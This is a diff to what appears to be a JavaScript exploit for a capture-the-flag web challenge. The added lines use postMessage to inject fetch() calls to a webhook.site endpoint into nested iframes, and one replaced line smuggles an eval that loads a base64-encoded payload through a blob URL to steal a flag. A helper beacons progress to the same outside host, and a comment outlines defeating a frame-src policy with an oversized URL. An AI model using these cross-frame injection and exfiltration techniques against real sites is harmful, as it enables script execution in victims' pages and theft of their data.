@@ -68,6 +68,12 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
          * that doesn't set frame-src. One possibility is to just load a long URL that will be blocked on balancer side
          */
 
+        // frame-level probe: which window owns our onmessage handler?
+        try { ifr1.contentWindow.postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl0')", '*'); } catch(e) {}
+        try { ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl1')", '*'); } catch(e) {}
+        try { ifr1.contentWindow[0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl2')", '*'); } catch(e) {}
+        try { ifr1.contentWindow[0][0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl3')", '*'); } catch(e) {}
+        B('probe-done');
         const longUrl = `https://sbx-aaa.ctf.openpandora.tech:18443/${'a'.repeat(200000)}`
 
         /**
@@ -92,7 +98,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
          */
 
         B('s5');
-        shimIfr.postMessage(`location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=evalnav'`, '*');
+        shimIfr.postMessage(`top[0][0][0][0].eval(\`top.location = URL.createObjectURL(new Blob(['<script>eval(atob("${btoa("(" + POC + ")()")}"))<\/script>'], {type: 'text/html'}))\`)`, '*');
 
         /** Steps 6, 10 execute the following:
          *  6. Iframe main page and select flag
